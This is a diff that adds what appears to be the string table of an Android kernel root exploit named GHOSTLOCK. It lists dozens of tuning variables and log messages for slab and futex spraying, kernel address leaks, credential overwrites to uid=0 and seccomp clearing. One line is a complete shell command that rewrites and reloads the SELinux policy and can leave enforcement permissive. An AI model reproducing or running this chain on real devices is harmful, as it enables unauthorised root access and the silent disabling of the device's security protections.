@@ -1,0 +1,170 @@
+     GHOSTLOCK_W1_LEAF=0         use the old rb_erase arm
+  --env-dump     every GHOSTLOCK_* knob, its value, and its source
+# GHOSTLOCK_HANDOFF=magisk -> MagiskSU single-session handoff (dace: 32-bit
+%s[+] %spayload creds normalised to uid=0 gid=0
+GHOSTLOCK_BALLOON_MB
+GHOSTLOCK_BALLOON_RELEASE
+GHOSTLOCK_CE
+GHOSTLOCK_CHILD_EXIT_SECS
+GHOSTLOCK_CONSUMER_CORE
+GHOSTLOCK_CORE
+GHOSTLOCK_DIAG
+GHOSTLOCK_FAKE_SECCOMP
+GHOSTLOCK_FLUSH
+GHOSTLOCK_FORCE_W1
+GHOSTLOCK_FORCE_W1=1 -> running W1 although SELinux already reads permissive
+GHOSTLOCK_HOME
+GHOSTLOCK_IDLE
+GHOSTLOCK_IDLE_CALM
+GHOSTLOCK_IDLE_MAXMS
+GHOSTLOCK_INIT_CRED_COPY
+GHOSTLOCK_INIT_PARITY
+GHOSTLOCK_INIT_TASK_ONCE
+GHOSTLOCK_KEEP_PERMISSIVE
+GHOSTLOCK_KSU_LOG
+GHOSTLOCK_LEAKS
+GHOSTLOCK_MAX_ATTEMPTS
+GHOSTLOCK_MCAST
+GHOSTLOCK_MCAST_ATTEMPTS
+GHOSTLOCK_MCAST_OFF
+GHOSTLOCK_MCAST_PROBE
+GHOSTLOCK_MCAST_RESTAMP
+GHOSTLOCK_MCAST_SHAPE
+GHOSTLOCK_MCAST_STAMP
+GHOSTLOCK_MCAST_TRIPLE_OFF
+GHOSTLOCK_MOVRECLAIM
+GHOSTLOCK_NO_COLOR
+GHOSTLOCK_OWNER_POOL
+GHOSTLOCK_PAIRS
+GHOSTLOCK_PAIR_WAIT
+GHOSTLOCK_PAYLOAD_DELAY
+GHOSTLOCK_PAYLOAD_LOG
+GHOSTLOCK_POST_ROUTE_SLEEP
+GHOSTLOCK_PRESTEAL
+GHOSTLOCK_PRESTEAL_HOLD
+GHOSTLOCK_PRESTEAL_PAIRS
+GHOSTLOCK_PSELECT_SHIFT
+GHOSTLOCK_PUBLISH_DIR
+GHOSTLOCK_RECIPE
+GHOSTLOCK_ROOT_SOCK
+GHOSTLOCK_ROOT_WATCHDOG
+GHOSTLOCK_ROUTE
+GHOSTLOCK_SENDM
+GHOSTLOCK_SENDS
+GHOSTLOCK_SETTLE
+GHOSTLOCK_SETTLE_MAXMS
+GHOSTLOCK_SETTLE_MINMS
+GHOSTLOCK_SETTLE_QUIET
+GHOSTLOCK_SETTLE_WINDOW
+GHOSTLOCK_SKIP_W1
+GHOSTLOCK_SKIP_W1=1 -> going straight to W2 (SELinux left enforcing)
+GHOSTLOCK_TASK_LEAK
+GHOSTLOCK_TCP_ATTEMPTS
+GHOSTLOCK_TCP_ROUTE
+GHOSTLOCK_TICK_LOG
+GHOSTLOCK_UID_BEACON
+GHOSTLOCK_W1_LEAF
+GHOSTLOCK_W1_TARGET
+GHOSTLOCK_W1_TARGET '%s' rejected: not a direct-map address
+GHOSTLOCK_W1_TARGET override -> 0x%016zx (NOT the SELinux flag)
+GHOSTLOCK_W1_UPSTREAM_SHAPE
+GHOSTLOCK_W2_MODE
+GHOSTLOCK_W2_SECOND
+GHOSTLOCK_W2_SECOND_FRESH
+GHOSTLOCK_W2_TARGET
+GHOSTLOCK_W2_TARGET override -> 0x%016zx (NOT the child's cred)
+GHOSTLOCK_W2_VALUE
+GHOSTLOCK_W3_AIM_DELTA
+GHOSTLOCK_W3_MODE_ONLY
+GHOSTLOCK_W3_MODE_VALUE
+GHOSTLOCK_WITNESS_GATE
+SELinux left PERMISSIVE ON PURPOSE (GHOSTLOCK_KEEP_PERMISSIVE=1): checkreqprot=0 and the policy was reloaded -- the two things that actually caused the 2026-10-02 flood are fixed -- but every denial is audited now, so watch `logcat -b all | grep -c 'avc: denied'` and reboot as soon as the session is over
+W1 payload: %s
+W1: SELinux
+W2 failed after 15 rounds
+W2 mode=%d (1 = value is our page, 2 = value is live init_cred)
+W2 owners: %d fresh tasks from the pool
+W2 second owners: %d fresh tasks from the pool
+W2 uid probe: no answer within 3s (expected whenever the child already went into the payload) -- using the parent-side CapEff read instead of declaring failure
+W2 value override -> live init_cred %016zx
+W2 verify got no answer (the child is already inside the payload, so it no longer services the uid pipe) but the cred store DID land (routed=1) -- running the second shot anyway: closing the pair is the only thing that lets that child commit credentials
+W2 witness: beacon lead_uid=%d lead_seccomp=%d -- NOT rooted
+W2: cred
+W2: real_cred (fresh page)
+W2b repair routed=%d
+W2b: repair init_cred+8
+W2b: repairing init_cred+8 (the cred swap's collateral)
+W3 aim delta %+ld -> flags=0x%016zx mode=0x%016zx
+W3 attempt %d mode route failed; backing off
+W3 attempt %d route failed; backing off
+W3 beacon line after 1s: %s
+W3 beacon line: %s
+W3 beacon: leader status unreadable (lead_errno in line) -> cred swap landed; W3 cannot be judged this way
+W3 beacon: no readable beacon file at %s
+W3 chain retry %d/3: parking rooted child
+W3 leaf direction probe failed; not writing blind
+W3 lost the child (status=0x%x); chain will retry
+W3 mode value = 0x%016zx -> UNCONDITIONAL arm; its low 4 bytes 0x%08x land in seccomp.mode (0 = disabled)
+W3 mode-only: TIF_SECCOMP write skipped
+W3 seccomp bypass failed after 3 chain rounds; ksud late-load will likely stay blocked
+W3 seccomp clear failed; ksud late-load will likely stay blocked
+W3-0: leaf dir
+W3: TIF_SECCOMP
+W3: TIF_SECCOMP+mode attempt %d/6
+W3: seccomp mode
+[GLROOT] payload: doors open
+[settle] +%lld.%01llds %s=%lld thr<=%lld (best=%lld) quiet=%d/%d
+[settle] churn metric = %s
+[settle] waiting for the machine's own quietest moment (floor %lld %s, need %d consecutive samples, min %lldms, cap %lldms, window %dms)
+[spray]   still finding collisions (%llds) %zu%% (futex 0x%zx/0x%zx)...
+[spray] UNMOVABLE seed: allocated %d order-%u blocks then released %d pairs BEFORE the first slab alloc (presteal=2)
+[spray] balloon RELEASED before the slab allocation: %zu MB (MemFree %lu -> %lu kB)
+[spray] balloon release failed: %m
+[spray] balloon: %ld MB held resident (movable)
+[spray] balloon: mmap %ld MB failed: %m
+[spray] early collision screen %zu/%zu at %zu%%
+[spray] finding futex collisions... +%lldms
+[spray] futex collisions found +%lldms
+[spray] futex collisions not found
+[spray] geometry slab_order=%u slab=%zu objs_per_slab=%zu frag=%zu send=%zu (pre/post=%zu spray=%zu prepare=%zu)
+[spray] leaked=%016zx slab_base=%016zx frag_order=%u
+[spray] mm spray + kernelsnitch ready (cpu=%d) +%lldms
+[spray] mm_struct leaked=0x%zx +%lldms
+[spray] order-%u pool: held %d frag blocks across %d pairs (presteal=1 hold_through=%d)
+[spray] payload ready +%lldms
+[spray] reclaim pair %d sndbuf=%d bytes -> up to %d frag pages
+[spray] reclaim: pairs=%d used=%d queued_frag_pages=%d attempts=%d last_errno=%d flush_poked(pre=%d post=%d) pool(held=%d seed=%d rel_pairs=%d) mov_pages=%d mov_us=%ld
+echo 0 > /sys/fs/selinux/checkreqprot 2>/dev/null; P=/data/local/tmp/.gl_policy_fix; cat /sys/fs/selinux/policy >$P 2>/dev/null; C=$(od -An -tu1 -j23 -N1 $P 2>/dev/null | tr -d ' '); if [ -n "$C" ]; then   printf '\0%03o' $((C | 192)) >$P.b23;   dd if=$P.b23 of=$P bs=1 seek=23 count=1 conv=notrunc 2>/dev/null; fi; B=$(od -An -tu4 -j12 -N4 /sys/fs/selinux/status 2>/dev/null | tr -d ' '); for i in $(seq 1 10); do   load_policy $P >/dev/null 2>&1;   A=$(od -An -tu4 -j12 -N4 /sys/fs/selinux/status 2>/dev/null | tr -d ' ');   [ -n "$A" ] && [ "$A" != "$B" ] && break;   sleep 1; done; rm -f $P $P.b23; restorecon -R /data/local/tmp /data/misc /data/system 2>/dev/null; sleep 3; restorecon -R /data/local/tmp 2>/dev/null; echo 0 > /sys/fs/selinux/checkreqprot 2>/dev/null; if [ -x /data/local/tmp/glstage.sh ]; then   HOME_DIR="$HOME_DIR" timeout 75 /system/bin/sh /data/local/tmp/glstage.sh;   echo "[*] stage rc=$?" >>/data/local/tmp/gl.out; fi; if [ "$GHOSTLOCK_KEEP_PERMISSIVE" = "1" ]; then   echo 0 > /sys/fs/selinux/enforce 2>/dev/null; else   echo 1 > /sys/fs/selinux/enforce 2>/dev/null; fi; true
+env: GHOSTLOCK_RECIPE=<file>  merge key=value defaults (caller wins)
+env: GHOSTLOCK_W1_TARGET=<hex>  store elsewhere (harmless probe)
+if [ "$GHOSTLOCK_DISABLE_MODULES" = "1" ]; then
+if [ "$GHOSTLOCK_HANDOFF" = "magisk" ]; then
+invalid GHOSTLOCK_CONSUMER_CORE=%s, using %d
+invalid GHOSTLOCK_CORE=%s, using %d
+mcast route done=%d calls=%d success=%d step=%d errno=%d restamps=%ld
+mcast route enter walk#%d self=%d cpu=%d waiter_tid=%d page=%016zx lock=%016zx task=%016zx target=%016zx value=%016zx off=%u attempts=%d probe=%d restamp=%ld
+mcast route missing page=%016zx lock=%016zx fops=%016zx
+mcast route seq=%d walk#%d lock=%016zx prev_ret=%d prev_errno=%d calls=%d success=%d restamps=%ld self=%d cpu=%d
+mcast route socket errno=%d
+mcast route won seq=%d walk#%d lock=%016zx
+mcast shape=%c tri=%u pc=%016zx right=%016zx left=%016zx lock=%016zx task=%016zx
+mcast_restamps
+owner pool can only offer init_task again and it was already walked this run (GHOSTLOCK_INIT_TASK_ONCE=1) -- refusing
+owner pool: disabled (GHOSTLOCK_OWNER_POOL=1 to enable)
+settle_counter
+settle_rate
+slot1 owner == slot0 owner (%016zx); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+spray_ctx
+witness: mmap failed errno=%d; no page witness this run
+witness: worker fork failed errno=%d
+witness: worker forked pid=%d (reads /proc/kpageflags as root)
+witness[%s]:   pagetype pbo=%d ord2 Unm=%u Mov=%u Rec=%u CMA=%u | ord0/1 Unm=%u,%u Mov=%u,%u
+witness[%s]:   pagetype unreadable (worker could not parse /proc/pagetypeinfo)
+witness[%s]:   window %s(block=4 pages; neighbours are compound heads too)
+witness[%s]: kpageflags read failed errno=%d -- page %016zx unverified
+witness[%s]: no answer within 600ms (worker busy/dead) -- page %016zx unverified
+witness[%s]: no worker yet (child not rooted) -- page %016zx unverified
+witness[%s]: page %016zx is NOT ours -- REFUSING to ignite on it (retry_write_stage will respray)
+witness[%s]: page=%016zx pfn=%llx flags=%016llx slab=%d buddy=%d chead=%d -> %s
+witness_read_pagetypeinfo.buf
+witness_worker_loop
